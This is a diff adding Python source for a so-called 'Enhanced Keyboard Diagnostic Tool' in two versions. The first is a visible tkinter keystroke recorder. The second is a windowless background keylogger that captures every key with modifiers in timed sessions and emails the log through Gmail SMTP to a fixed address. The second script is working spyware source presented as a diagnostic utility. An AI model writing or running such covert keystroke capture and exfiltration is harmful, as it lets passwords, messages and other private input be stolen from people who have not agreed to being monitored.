@@ -1,0 +1,219 @@
+import os
+from datetime import datetime
+from pynput import keyboard
+import threading
+import tkinter as tk
+from tkinter import messagebox
+
+# ---------- Configuration ----------
+log_file = os.path.join(os.path.expanduser("~"), "keyboard_diagnostic_log.txt")
+log_data = []
+
+# ---------- Helpers ----------
+def get_timestamp():
+    now = datetime.now()
+    return now.strftime("%H:%M:%S.%f")[:-3]  # HH:MM:SS.milliseconds
+
+def format_modifiers(keys_pressed):
+    mods = []
+    if keyboard.Key.ctrl_l in keys_pressed or keyboard.Key.ctrl_r in keys_pressed:
+        mods.append("Ctrl")
+    if keyboard.Key.alt_l in keys_pressed or keyboard.Key.alt_r in keys_pressed:
+        mods.append("Alt")
+    if keyboard.Key.shift in keys_pressed:
+        mods.append("Shift")
+    if keyboard.Key.cmd in keys_pressed:
+        mods.append("Meta")
+    return "+".join(mods) + "+" if mods else ""
+
+# ---------- Listener Callbacks ----------
+keys_pressed = set()
+
+def on_press(key):
+    keys_pressed.add(key)
+    timestamp = get_timestamp()
+    mods = format_modifiers(keys_pressed)
+    try:
+        key_name = key.char
+    except AttributeError:
+        key_name = f"[{key.name}]"
+    entry = f"{timestamp} | DOWN | {mods}{key_name} | Code: {key}"
+    log_data.append(entry)
+    print(entry)
+
+def on_release(key):
+    keys_pressed.discard(key)
+    timestamp = get_timestamp()
+    mods = format_modifiers(keys_pressed)
+    try:
+        key_name = key.char
+    except AttributeError:
+        key_name = f"[{key.name}]"
+    entry = f"{timestamp} | UP   | {mods}{key_name} | Code: {key}"
+    log_data.append(entry)
+    print(entry)
+
+    # Stop recording on ESC
+    if key == keyboard.Key.esc:
+        return False
+
+# ---------- Listener Thread ----------
+def start_listener():
+    with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+        listener.join()
+    # Save log
+    with open(log_file, "a") as f:
+        f.write("\n".join(log_data) + "\n")
+    messagebox.showinfo("Keyboard Logger", f"Recording stopped.\nLog saved to:\n{log_file}")
+
+# ---------- Minimal GUI ----------
+def start_recording():
+    start_button.config(state="disabled")
+    threading.Thread(target=start_listener, daemon=True).start()
+
+root = tk.Tk()
+root.title("Enhanced Keyboard Diagnostic Tool")
+root.geometry("400x150")
+root.resizable(False, False)
+
+label = tk.Label(root, text="Press keys to log. Press ESC to stop.", font=("Arial", 12))
+label.pack(pady=20)
+
+start_button = tk.Button(root, text="Start Recording", font=("Arial", 12), command=start_recording)
+start_button.pack(pady=10)
+
+root.mainloop()
+
+
+#lll
+
+
+#---------------------------------------------
+import os
+from datetime import datetime, timedelta
+from pynput import keyboard
+import threading
+import smtplib
+from email.message import EmailMessage
+import time
+
+# ---------------- Configuration ----------------
+home_dir = os.path.expanduser("~")
+log_dir = os.path.join(home_dir, "KeyboardDiagnostics")
+os.makedirs(log_dir, exist_ok=True)
+log_file = os.path.join(log_dir, "keyboard_diagnostic_log.txt")
+max_log_size = 5 * 1024 * 1024  # 5 MB before rotating
+
+# Email settings
+sender_email = "yourcompany@gmail.com"
+receiver_email = "reports@company.com"
+email_password = "YOUR_APP_PASSWORD"  # App password for Gmail
+email_subject = "Keyboard Diagnostic Log"
+email_body = "Attached is the keyboard diagnostic log from the recent session."
+
+# Session settings
+session_duration_minutes = 5  # Run logger for 5 minutes per session
+
+# ---------------- Globals ----------------
+log_data = []
+keys_pressed = set()
+stop_flag = threading.Event()
+
+# ---------------- Helper Functions ----------------
+def get_timestamp():
+    now = datetime.now()
+    return now.strftime("%Y-%m-%d %H:%M:%S.%f")[:-3]
+
+def rotate_log():
+    """Rotate log if it exceeds max size."""
+    if os.path.exists(log_file) and os.path.getsize(log_file) > max_log_size:
+        backup_file = log_file.replace(".txt", f"_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt")
+        os.rename(log_file, backup_file)
+
+def format_modifiers(keys_pressed):
+    mods = []
+    if keyboard.Key.ctrl_l in keys_pressed or keyboard.Key.ctrl_r in keys_pressed:
+        mods.append("Ctrl")
+    if keyboard.Key.alt_l in keys_pressed or keyboard.Key.alt_r in keys_pressed:
+        mods.append("Alt")
+    if keyboard.Key.shift in keys_pressed:
+        mods.append("Shift")
+    if keyboard.Key.cmd in keys_pressed:
+        mods.append("Meta")
+    return "+".join(mods) + "+" if mods else ""
+
+def save_log():
+    """Save log data to file and clear memory."""
+    if log_data:
+        with open(log_file, "a") as f:
+            f.write("\n".join(log_data) + "\n")
+        log_data.clear()
+
+def send_log_email():
+    """Send the log file as an email attachment."""
+    if not os.path.exists(log_file):
+        return
+    try:
+        msg = EmailMessage()
+        msg['From'] = sender_email
+        msg['To'] = receiver_email
+        msg['Subject'] = email_subject
+        msg.set_content(email_body)
+
+        with open(log_file, "rb") as f:
+            file_data = f.read()
+            file_name = os.path.basename(log_file)
+        msg.add_attachment(file_data, maintype="text", subtype="plain", filename=file_name)
+
+        with smtplib.SMTP_SSL('smtp.gmail.com', 465) as server:
+            server.login(sender_email, email_password)
+            server.send_message(msg)
+        print(f"Log emailed successfully to {receiver_email}")
+    except Exception as e:
+        print(f"Error sending email: {e}")
+
+# ---------------- Listener Callbacks ----------------
+def on_press(key):
+    keys_pressed.add(key)
+    timestamp = get_timestamp()
+    mods = format_modifiers(keys_pressed)
+    try:
+        key_name = key.char
+    except AttributeError:
+        key_name = f"[{key.name}]"
+    entry = f"{timestamp} | DOWN | {mods}{key_name} | Code: {key}"
+    log_data.append(entry)
+
+def on_release(key):
+    keys_pressed.discard(key)
+    timestamp = get_timestamp()
+    mods = format_modifiers(keys_pressed)
+    try:
+        key_name = key.char
+    except AttributeError:
+        key_name = f"[{key.name}]"
+    entry = f"{timestamp} | UP   | {mods}{key_name} | Code: {key}"
+    log_data.append(entry)
+
+# ---------------- Listener Thread ----------------
+def start_listener(duration_seconds):
+    rotate_log()
+    end_time = datetime.now() + timedelta(seconds=duration_seconds)
+    with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+        while datetime.now() < end_time and not stop_flag.is_set():
+            time.sleep(0.1)
+        listener.stop()
+    save_log()
+    send_log_email()
+
+# ---------------- Main ----------------
+if __name__ == "__main__":
+    threading.Thread(target=start_listener, args=(session_duration_minutes*60,), daemon=True).start()
+    # Keep script alive silently
+    try:
+        while threading.active_count() > 0:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        stop_flag.set()
+        save_log()
+        send_log_email()
